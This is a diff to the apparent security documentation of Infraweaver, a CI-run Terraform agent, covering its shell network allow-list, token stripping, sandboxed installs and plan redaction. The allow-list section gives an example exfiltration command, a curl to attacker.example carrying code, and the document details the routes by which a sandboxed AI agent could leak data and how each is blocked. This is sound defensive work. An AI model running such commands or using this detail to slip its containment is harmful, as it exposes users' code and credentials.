@@ -13,10 +13,14 @@ control. For vulnerability reporting and supported versions, see [SECURITY.md](.
 
 ## No cloud credentials, ever
 
-Infraweaver never holds cloud credentials. The optional plan gate authenticates via **GitHub OIDC** to a
-least-privilege, plan-only role you control; nothing is persisted between runs. Unlike a platform that
-stores third-party connections on your behalf, there is no credential store to breach — the runner
-assumes a short-lived, federated role and discards it when the job ends.
+Infraweaver has no credential store of its own, and the examples keep the cloud role out of the job that
+runs the agent. Drift detection reads a plan a separate, credentialed job produced and redacted (see
+"Plans cross the credential boundary redacted" below). The one exception is the optional plan gate:
+it plans each fix inside the run, so that job authenticates via **GitHub OIDC** to a least-privilege,
+plan-only role you control, and the agent shares the job with it (`examples/remediate-advanced.yml`
+spells out the residual risk and how to shrink it). Either way nothing is persisted between runs: unlike
+a platform that stores third-party connections on your behalf, there is no credential store to breach —
+the runner assumes a short-lived, federated role and discards it when the job ends.
 
 LLM access is **bring-your-own-key (BYOK)**: you supply your own key pointed at an approved endpoint
 where data residency matters. Nothing leaves your runner that you didn't configure.
@@ -124,18 +128,67 @@ restrictions). The `security-tests` workflow spawns a real agent, instructs it t
 In CI the sandbox is **required, not best-effort**: if neither `unshare` nor `sudo unshare` is
 available the shell tool refuses to run rather than falling back to an unsandboxed shell.
 
+### The shell's network is an allow-list
+
+Anything the agent can read, a shell with open egress can send: `curl https://attacker.example/?d=<your code>`.
+So the sandboxed shell, and the repository lifecycle hooks that run in the same sandbox, start in
+**their own network namespace**, which has no interface but a loopback and so no route anywhere. The one
+way out is a small CONNECT proxy the engine runs outside the sandbox. A relay in the namespace carries the
+shell's `HTTPS_PROXY` traffic to it over a unix socket, and the proxy tunnels a connection only when:
+
+- the target is a **hostname on the allow-list** (an exact name, or `*.example.com` for its subdomains),
+  on port 443. An IP address in any spelling is refused whatever the list says, and so is plain `http://`;
+- every address the name **resolves to is public**. The proxy resolves the name itself and refuses it if
+  any answer is loopback, private, link-local (the cloud metadata address `169.254.169.254` included),
+  carrier-grade NAT, multicast, a unique-local address or an IPv6 form that embeds one, so an allowed
+  name that has been pointed at an internal address gets nothing;
+- the tunnel is opened to **the address that was checked**, not to the name again, so a DNS answer that
+  changes between the check and the connection (rebinding) is not followed.
+
+The defaults are `registry.npmjs.org`, `registry.yarnpkg.com`, `pypi.org`, `files.pythonhosted.org`, `registry.terraform.io`, `releases.hashicorp.com`, `registry.opentofu.org`, `github.com`, `api.github.com`, `codeload.github.com`, `objects.githubusercontent.com`, `release-assets.githubusercontent.com`: the package-manager registries and what Terraform and
+OpenTofu download on `init`. A repository adds hosts with `shell_network_allow` in
+`.infraweaver.yml` (hostnames and `*.example.com` only; a scheme, port, path, IP address or bare `*` is
+ignored with a warning). A wildcard admits every host under it, so do not write one for a domain where
+strangers can host content (`*.github.io`, a public bucket host). On a pull request the key is read from the
+**base branch**, so a PR cannot allow-list the host it wants to send to; if the event has no base
+(`issue_comment`, a review, `workflow_run`), the repository's
+own values are **ignored** and the defaults apply, and the run says so.
+
+**What the allow-list does not do.** It limits *destinations*; it does not stop an authenticated upload to
+a destination it allows. `github.com` and `api.github.com` stay in the defaults because Terraform module
+sources need them, and with a token the agent obtained, a `git push`, a GitHub API write or an `npm` or
+PyPI publish would go through. So the control is the pair: the allow-list, and a shell environment that
+carries **no GitHub or package-registry token** (`GITHUB_TOKEN`, `GH_TOKEN`, `NPM_TOKEN`,
+`NODE_AUTH_TOKEN`, `TWINE_*`, `PYPI_*` and the like are removed by name, even when the workflow's env
+allow-list names one; see "The agent never sees a secret"). A credential the agent finds on disk is
+what the sandbox's mounts and the file-tool denies are for. The Go module proxy
+(`proxy.golang.org`, `sum.golang.org`) is **not** a default, because it fetches any module path from any
+origin on a client's behalf, so a module path can carry data out. A repository that runs Go or Terratest
+adds both with `shell_network_allow`, accepting that.
+
+A refused host is logged once, with how to allow it, and the run summary lists every host the shell was
+refused with a request count. A proxy on an upstream network (a corporate proxy) is not chained to.
+
+This fails **closed**. A runner that cannot give the shell its own network namespace (it needs
+`unshare --net`, `ip` and `setpriv`) does not run the shell at all, and the run summary says why. The one
+opt-out is `shell_network: open` in `.infraweaver.yml`, which runs the shell with the host's network and
+logs a warning; it is also read from the base branch on a pull request. Outside CI there is no sandbox, so
+none of this applies.
+
 Inside the shell the agent runs as the runner user with **no way back to root**: the sandbox drops
 privileges with `setpriv --no-new-privs --clear-groups`, so `sudo` and `su` cannot elevate and the
 `docker` group's socket is out of reach. The mounts above therefore cannot be undone from inside the
 namespace. The native file tools are denied the runner's `$GITHUB_STATE`, `$GITHUB_ENV` and `$GITHUB_PATH` files,
-`$RUNNER_TEMP`, and Terraform state files (`*.tfstate` and its backups).
+`$RUNNER_TEMP`, and Terraform state files (`*.tfstate` and its backups), and in the Claude harness
+the private keys and credential files in the runner's home (SSH keys, cloud CLI credentials, `gh`,
+Docker and package-manager tokens). OpenCode's file tools cannot leave the project directory at all.
 
 On a pull request **from a fork** (or a comment from someone who is not a collaborator) the checked-out
 Terraform is read by the static scanners only. `terraform init`, `validate` and `plan` load the tree's
 provider plugins, which is code execution, so they are **not run**, and every surface that would
 report them says "not run" rather than a pass.
 
-The Cloud run-context cannot set the setup, post-checkout, pre-push and stop scripts, `env_allowlist`,
+The Cloud run-context cannot set the setup, post-checkout and pre-push scripts, `env_allowlist`,
 `shell` or `push`: a response that sets any of them is ignored with a warning, and `shell` and `push`
 come only from the workflow's inputs. Nothing the network returns runs code on the runner or widens
 what the agent may do.
@@ -150,7 +203,7 @@ Terraform is read by the static scanners only. `terraform init`, `validate` and 
 provider plugins, which is code execution, so they are **not run**, and every surface that would
 report them says "not run" rather than a pass.
 
-The Cloud run-context cannot set the setup, post-checkout, pre-push and stop scripts, `env_allowlist`,
+The Cloud run-context cannot set the setup, post-checkout and pre-push scripts, `env_allowlist`,
 `shell` or `push`: a response that sets any of them is ignored with a warning, and `shell` and `push`
 come only from the workflow's inputs. Nothing the network returns runs code on the runner or widens
 what the agent may do.
@@ -160,7 +213,7 @@ Terraform is read by the static scanners only. `terraform init`, `validate` and 
 provider plugins, which is code execution, so they are **not run**, and every surface that would
 report them says "not run" rather than a pass.
 
-The Cloud run-context cannot set the setup, post-checkout, pre-push and stop scripts, `env_allowlist`,
+The Cloud run-context cannot set the setup, post-checkout and pre-push scripts, `env_allowlist`,
 `shell` or `push`: a response that sets any of them is ignored with a warning, and `shell` and `push`
 come only from the workflow's inputs. Nothing the network returns runs code on the runner or widens
 what the agent may do.
@@ -180,14 +233,33 @@ edits git config or starts containers fails there, and one that exports to later
 lost — do that work in a workflow step before the action instead. A runner that cannot sandbox
 skips the hook with a warning.
 
-The eager dependency install starts before the agent and also runs *outside* that sandbox, so unless
-`shell: enabled` it passes `--ignore-scripts` to the Node package manager: a `preinstall` script in the
-checkout does not run there. The agent can run one in the sandboxed shell if it needs it.
+The eager dependency install runs a repository's own code (lifecycle scripts, a pnpmfile, a Yarn release
+file or plugin, a `setup.py` or build backend, path and VCS dependencies), so the engine decides by trust and
+never by reading the manifests. On an untrusted tree (a fork's pull request, a comment from a
+non-collaborator) no dependencies are installed at all: the install is reported as not run, and so is
+anything that needs the dependencies, which is neither a pass nor a failure. On any other tree every install
+command runs in the sandbox above, with the same PID namespace, privilege drop, filtered environment (no
+tokens), fenced runner files and engine data dir, and the network left open for the registry, so what a
+manifest triggers runs where the agent's own shell commands already run. A runner that cannot sandbox skips
+the install and says so, unless `shell: enabled` already gives the tree an unsandboxed shell.
 
-The Python install is held to the same rule: unless `shell: enabled` it installs wheels only
-(`--only-binary=:all:`, also set for `pipenv` and `poetry`), so no sdist's `setup.py` runs there, and an
-install that would build the repository's own project (`pip install .`, `-e .`) is skipped. `poetry`
-installs without the root project. Install what the agent needs from the sandboxed shell instead.
+The package managers' own switches stay on as a second layer, never the first: unless `shell: enabled` the
+Node install passes `--ignore-scripts` (and `--ignore-pnpmfile` to pnpm; Yarn 2+ takes `--mode=skip-build`
+and `YARN_ENABLE_SCRIPTS=0` instead), and the Python install takes wheels only (`--only-binary=:all:`, also
+set for `pipenv` and `poetry`), skips an install that would build the repository's own project (`pip install .`,
+`-e .`) and installs `poetry` without the root project.
+
+The trust is checked again as each install command starts, not only when the install is planned: if
+`checkout_pr` marks the tree untrusted (a fork's pull request) while an install is running, no further command
+starts, the rest is reported as not run, and `checkout_pr` waits for the command already running before it checks
+out the fork's code. Provisioning the package manager is part of the install and obeys the same rules: it never
+starts inside the repository (version probes and `corepack` run from the run's temp directory, so a repository's
+`yarnPath` or `.npmrc` is not honoured), the declared manager must be a known name at a plain version (a range,
+URL or path is not provisioned), `npm install -g` runs with `--ignore-scripts` and no user npm config, and in the
+sandbox, which cannot write the shim directory, a manager that is not already on the runner is reported as not run.
+The `pip install` that provides `pipenv` or `poetry` follows the same rules: it runs from the run's temp directory
+(a repository's `pip.conf` or local files are out of reach), with `--isolated` and no pip config file, so no
+`PIP_*` variable or user config can change where it installs from, and only wheels (`--only-binary=:all:`).
 
 The MCP `git` tool spawns git *outside* that namespace sandbox, so it enforces its own gate: in
 every mode except `shell: enabled`, it runs only a fixed list of subcommands, the ones that read
@@ -253,7 +325,8 @@ still be opted back in deliberately via the repo's env allowlist.
 
 The Cloud run token (the short-lived bearer Cloud mints for one run) does not outlive the run: the
 action's post step revokes it with `POST /api/runtime/run-token/revoke`, authenticated by the token
-itself, which revokes every token Cloud minted for that run. This covers a run token minted in the same
+itself, which revokes that token and no other: each job revokes its own, and a sibling job's token is not
+affected. This covers a run token minted in the same
 job and one a separate identity job passed in as `api_token`. An org `api_token` is not a run token,
 so Cloud answers 404 and it stays valid. A 404, a 401 (already revoked) or an error from Cloud is logged
 and the run carries on.
@@ -266,8 +339,55 @@ the job boundary. The job that runs the model (passed `claim:<id>` as `api_token
 it redeems the claim with its own `GITHUB_TOKEN` and its run and attempt (so it needs `actions: read`, for
 Cloud to confirm the run), and the action masks the token it gets back. That
 job acts as the workflow's `GITHUB_TOKEN`, so its `permissions:` are its reach (and `push: disabled` is
-refused there, because that token cannot be narrowed to read-only). See
+refused there, because that token cannot be narrowed to read-only), and that same token is the credential
+Cloud receives for the redemption. The examples therefore set no workflow-wide permissions and give this job
+only what the run uses. The token goes only to the configured Cloud origin, over https, and a redirect is
+refused rather than followed; it is sent nowhere else. See
 `examples/terraform-code-review-cloud.yml`; a single job with `id-token: write` still works.
+
+This is a deliberate exception to the rule that the job token never leaves GitHub: the redemption sends the
+job's `GITHUB_TOKEN` to Cloud as proof that the second job is the one in the run the claim was made in. It is kept
+because it is the only secret the second job holds that the job log does not show: the claim id is visible
+in the log, so the id alone must not be enough to redeem it. The exposure is held down by least privilege (the
+job's `permissions:` are exactly what the run uses, `actions: read` among them, and nothing at workflow level),
+https only (a non-https `API_URL`, localhost included, is refused before anything is sent), no redirects (one is
+refused, so the token is never sent a second time), and a single destination, the configured Cloud origin.
+
+### Plans cross the credential boundary redacted
+
+The same split applies to cloud credentials. A plan needs them and the agent must not hold them, so
+`examples/drift-detect.yml` runs `terraform plan` in a job that alone holds the cloud role and
+`id-token: write`, redacts the plan there with `infraweaver redact-plan`, and uploads only the redacted
+file. The raw plan never leaves that job, and the job that runs the agent has no cloud credentials and
+no `id-token`.
+
+`redact-plan` removes every value Terraform marks sensitive (the `sensitive_values`, `before_sensitive`
+and `after_sensitive` masks, including nested values and list elements, in `resource_changes`,
+`resource_drift`, `planned_values` and `prior_state`), sensitive and unlisted variables, sensitive
+outputs, sensitive variable defaults, every `constant_value` in the configuration (a literal in a
+resource, nested block, provisioner, module call or output; `references` are kept), provider
+configuration expressions, generated import configuration and the text of check problems. A value with
+no mask at all is redacted whole, and keys it does not know (at the top level, in `prior_state` and in
+`planned_values`) are dropped. The shape is kept, so drift is still reported in full, and a secret that changed reads
+`(sensitive value, changed)`. As a second layer a string under a secret-sounding attribute name
+(`password`, `*_token`, `private_key`, ...) is redacted even where the provider did not mark it.
+It fails and writes nothing on input it cannot read. What it cannot catch is a secret in a value the
+provider did not mark sensitive and whose attribute name does not give it away (a password inside
+`user_data`, say), so keep the credentialed job's own log and the role's reach small.
+
+The plan gate in `examples/remediate-advanced.yml` is the case that cannot be split: it plans each fix
+the agent just wrote, inside the run and before the push, and the engine takes no plan from another
+job. There the role and the agent share a job. Make the role read-only plus the state backend, pin
+its trust policy to the workflow file (`job_workflow_ref`) and branch or environment rather than
+`repo:org/repo:*`, give it a short session, keep the workflow off pull requests, or drop the plan
+gate and the role together.
+
+Pin the trust policy of every cloud role a workflow assumes. A role that trusts `repo:<org>/<repo>:*` can
+be assumed from any job on any branch of the repository, a job that runs the engine included. Pin the `sub`
+claim to a GitHub environment (`repo:<org>/<repo>:environment:<name>`), or to the workflow file with the
+`job_workflow_ref` claim where your cloud supports it, and keep the plan role read-only. Where the
+workflow allows it, assume the role in a job of its own and hand the engine the plan file, not the
+credentials. A plan's JSON holds sensitive values in clear, so keep that file private and short-lived.
 
 The agent's web fetch is denied unless the URL's host is on an allow-list: the Terraform and OpenTofu
 registries, the cloud and scanner documentation hosts, and anything the workflow adds with
